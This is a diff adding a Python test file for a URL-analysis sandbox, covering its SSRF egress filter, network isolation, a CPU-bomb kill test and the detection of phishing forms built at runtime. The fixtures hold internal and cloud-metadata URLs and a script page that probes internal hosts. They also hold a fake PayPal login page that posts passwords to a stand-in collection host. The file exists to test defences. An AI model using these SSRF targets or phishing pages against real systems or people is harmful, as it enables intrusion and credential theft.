@@ -1,0 +1,138 @@
+"""Sandbox / SSRF tests. The isolation tests need root + namespaces + chromium; they are skipped (not faked) where the host lacks them."""
+import json
+import os
+import socket
+import subprocess
+import sys
+import threading
+import time
+import unittest
+
+sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+from hyper.sandbox import egress, runner
+
+
+class Ssrf(unittest.TestCase):
+    BAD = ["http://127.0.0.1/", "http://localhost:8080/", "http://169.254.169.254/latest/meta-data/", "http://2130706433/", "http://0x7f.0.0.1/",
+           "http://[::1]/", "http://[::ffff:127.0.0.1]/", "http://10.0.0.5/", "http://172.16.0.1/", "http://192.168.1.1/", "http://100.64.0.1/",
+           "http://0/", "http://metadata.google.internal/", "http://[fd00:ec2::254]/", "http://[::ffff:a9fe:a9fe]/", "file:///etc/passwd",
+           "ftp://example.com/", "gopher://127.0.0.1/", "http://user:pw@1.1.1.1/", "http://1.1.1.1:22/", "http://1.1.1.1:6379/"]
+
+    def test_all_internal_forms_refused(self):
+        for u in self.BAD:
+            ok, why = egress.check_url(u)
+            self.assertFalse(ok, u)
+
+    def test_public_address_allowed(self):
+        self.assertTrue(egress.check_url("http://1.1.1.1/")[0])
+        self.assertTrue(egress.check_url("https://8.8.8.8:8443/x")[0])
+
+    def test_runner_refuses_before_starting_anything(self):
+        r = runner.analyze("http://169.254.169.254/latest/meta-data/")
+        self.assertEqual(r["status"], "refused")
+
+
+@unittest.skipUnless(runner.available()[0], "sandbox prerequisites missing: " + runner.available()[1])
+class Isolation(unittest.TestCase):
+    def test_empty_network_namespace_cannot_reach_host_services(self):
+        srv = socket.socket(); srv.bind(("0.0.0.0", 0)); srv.listen(5); port = srv.getsockname()[1]; hits = []
+        srv.settimeout(0.5)
+
+        def acc():
+            end = time.time() + 6
+            while time.time() < end:
+                try:
+                    c, a = srv.accept(); hits.append(a); c.close()
+                except OSError:
+                    pass
+        t = threading.Thread(target=acc, daemon=True); t.start()
+        code = ("import socket,sys\nfor h in ('127.0.0.1','%s'):\n  s=socket.socket(); s.settimeout(2)\n  try: s.connect((h,%d)); print('CONNECTED',h)\n  except OSError as e: print('blocked',h)\n" %
+                (socket.gethostbyname(socket.gethostname()), port))
+        out = subprocess.run(["unshare", "--net", "--pid", "--fork", "--mount-proc", sys.executable, "-c", code], capture_output=True, text=True, timeout=20).stdout
+        t.join()
+        self.assertNotIn("CONNECTED", out); self.assertEqual(hits, [])
+
+    def test_hostile_page_cannot_reach_internal_targets_and_is_contained(self):
+        srv = socket.socket(); srv.bind(("0.0.0.0", 0)); srv.listen(5); port = srv.getsockname()[1]; hits = []
+        srv.settimeout(0.5); stop = []
+
+        def acc():
+            while not stop:
+                try:
+                    c, a = srv.accept(); hits.append(a); c.close()
+                except OSError:
+                    pass
+        t = threading.Thread(target=acc, daemon=True); t.start()
+        me = socket.gethostbyname(socket.gethostname())
+        html = """<html><body><script>
+        const targets=['http://127.0.0.1:%(p)d/','http://localhost:%(p)d/','http://%(me)s:%(p)d/','http://169.254.169.254/latest/meta-data/','http://10.0.0.1/','http://[::1]:%(p)d/','http://2130706433:%(p)d/'];
+        window.__r=[]; Promise.all(targets.map(u=>fetch(u,{mode:'no-cors'}).then(()=>window.__r.push('OK '+u)).catch(()=>window.__r.push('fail '+u)))).then(()=>{
+          try{ const w=new WebSocket('ws://127.0.0.1:%(p)d/'); w.onopen=()=>window.__r.push('WSOPEN'); }catch(e){}
+          setTimeout(()=>{document.body.setAttribute('data-res', window.__r.join('|'))},1500); });
+        alert('x'); prompt('pw?'); window.open('http://127.0.0.1:%(p)d/pop');
+        const a=document.createElement('a'); a.href='data:text/plain,hi'; a.download='x.txt'; document.body.appendChild(a); a.click();
+        document.body.insertAdjacentHTML('beforeend','<form action="https://evil.example/x"><input type=password name=p></form>');
+        </script></body></html>""" % {"p": port, "me": me}
+        r = runner.analyze("http://sandbox-test.example/", timeout=20, _test_html=html)
+        time.sleep(1); stop.append(1); t.join()
+        self.assertEqual(r["status"], "ok", r)
+        self.assertEqual(hits, [], "the sandboxed page reached a host service")
+        self.assertTrue(all(not e["allowed"] for e in r["egress"] if e["host"] in ("127.0.0.1", "localhost", me, "169.254.169.254", "10.0.0.1")))
+        self.assertEqual(r["dom_stats"]["pw"], 1)                      # the DOM after execution shows the injected credential form
+        self.assertGreaterEqual(len(r["dialogs"]), 1)                  # dialogs were dismissed, not blocking
+        import re
+        res = re.search(r'data-res="([^"]*)"', r["dom_html"])
+        self.assertIsNotNone(res, "page script did not finish its probes")
+        self.assertNotIn("WSOPEN", res.group(1))
+        # a no-cors fetch that gets the proxy's own 403 page resolves as "OK" (opaque); what matters is that the proxy refused and nothing arrived
+        refused = {e["host"] for e in r["egress"] if not e["allowed"]}
+        self.assertIn("10.0.0.1", refused)      # 169.254.x / 127.x bypass the proxy inside Chromium but the empty netns has no route for them
+
+    def test_cpu_bomb_is_killed_and_workdir_removed(self):
+        import glob
+        before = set(glob.glob("/tmp/hp-sbx-*"))
+        html = "<html><body><script>while(true){}</script></body></html>"
+        t0 = time.time()
+        r = runner.analyze("http://sandbox-test.example/", timeout=8, _test_html=html)
+        self.assertLess(time.time() - t0, 25)
+        self.assertIn(r["status"], ("ok", "error"))
+        time.sleep(1)
+        self.assertEqual(set(glob.glob("/tmp/hp-sbx-*")) - before, set())
+        left = subprocess.run(["pgrep", "-f", "hp-sbx-"], capture_output=True, text=True).stdout.strip()
+        self.assertEqual(left, "", "browser processes left behind")
+
+
+if __name__ == "__main__":
+    unittest.main()
+
+
+@unittest.skipUnless(runner.available()[0], "sandbox prerequisites missing")
+class DynamicLayer(unittest.TestCase):
+    """Static page looks harmless; JavaScript builds a credential form at runtime. Static analysis alone must miss it, the dynamic layer must catch it."""
+    HTML = ("<html><head><title>Account verification</title></head><body><h1>Verify your PayPal account</h1><div id=r></div><script>"
+            "setTimeout(()=>{document.getElementById('r').innerHTML='<form action=\"https://collect.example.top/p.php\" method=post>"
+            "<input name=email placeholder=Email><input type=password name=pw placeholder=Password><button>Sign in</button></form>';},200);"
+            "prompt('Enter code');</script></body></html>")
+
+    def _run(self, dynamic_on):
+        from unittest import mock
+        from hyper import config
+        from hyper.analysis import content
+        url = "http://sandbox-test.example/"
+        real = runner.analyze
+        with mock.patch.object(config, "DYNAMIC_ANALYSIS", dynamic_on), \
+             mock.patch.object(content, "fetch", return_value=(url, 200, self.HTML, [url])), \
+             mock.patch.object(runner, "analyze", lambda u, timeout=25, upstream=None, _test_html=None: real(u, timeout, upstream, _test_html=self.HTML)):
+            return content.analyze(url, lambda h: (".".join(h.split(".")[-2:]), None) and ".".join(h.split(".")[-2:]))
+
+    def test_dynamic_off_reports_skipped_and_misses_runtime_form(self):
+        r = self._run(False)
+        self.assertEqual(r["dynamic"]["status"], "skipped")
+        self.assertNotIn("dynamic_password_field", {e["type"] for e in r["evidence"]})
+
+    def test_dynamic_on_finds_runtime_credential_form(self):
+        r = self._run(True)
+        self.assertEqual(r["dynamic"]["status"], "ok", r["dynamic"])
+        kinds = {e["type"] for e in r["evidence"]}
+        self.assertIn("dynamic_password_field", kinds); self.assertIn("dialogs", kinds)
+        self.assertGreater(r["dynamic"]["rendered_prob_phishing"], 0.5)
